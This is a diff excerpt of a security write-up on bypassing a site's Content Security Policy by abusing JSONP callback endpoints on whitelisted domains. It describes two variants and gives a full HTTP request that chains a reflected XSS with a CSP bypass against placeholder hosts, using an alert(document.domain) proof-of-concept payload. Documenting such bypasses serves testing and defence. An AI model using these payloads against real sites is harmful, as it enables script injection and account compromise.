@@ -3,6 +3,7 @@
 ## Overview
 
 CSP `script-src` whitelisting broad domain patterns vulnerable when any endpoint on whitelisted domain reflects user input w/ `Content-Type: application/javascript`. Two variants:
+
 - **Variant 1**: Classic JSONP callback reflection — inject `<script src>` to callback endpoint on whitelisted domain.
 - **Variant 2**: JSONP callback slash injection — exploit lenient callback validation permitting `/` + DOM-element id-based global refs → invoke arbitrary functions through JS division operator evaluation.
 
@@ -44,6 +45,7 @@ alert(document.domain)(...)
 ```
 
 **Chain XSS w/ CSP bypass:**
+
 ```http
 GET /jobs-search.html?location=1"><script%20src%3D//analytics.target.example.com/tpm%3Ftpm_cb%3Dalert(document.domain)>// HTTP/1.1
 Host: careers.target.example.com
